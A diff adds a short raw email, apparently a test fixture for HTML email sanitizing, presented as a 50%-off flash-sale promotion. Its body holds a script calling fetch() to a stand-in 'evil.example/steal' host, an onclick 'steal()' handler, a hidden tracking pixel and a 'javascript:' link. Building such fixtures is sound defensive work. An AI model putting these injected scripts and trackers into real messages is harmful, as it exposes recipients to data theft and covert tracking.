@@ -1,0 +1,15 @@
+From: Deals <deals@shop.example>
+To: me@example.com
+Subject: Flash sale
+Date: Wed, 26 Nov 2026 09:00:00 +0000
+Message-ID: <promo-1@shop.example>
+List-Unsubscribe: <https://shop.example/unsub>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head><style>p{color:red}</style></head><body>
+<script>fetch("https://evil.example/steal")</script>
+<p onclick="steal()">Everything is <b>50% off</b> today only.</p>
+<img src="https://tracker.example/pixel.gif" width="1" height="1">
+<a href="javascript:alert(1)">click</a>
+</body></html>
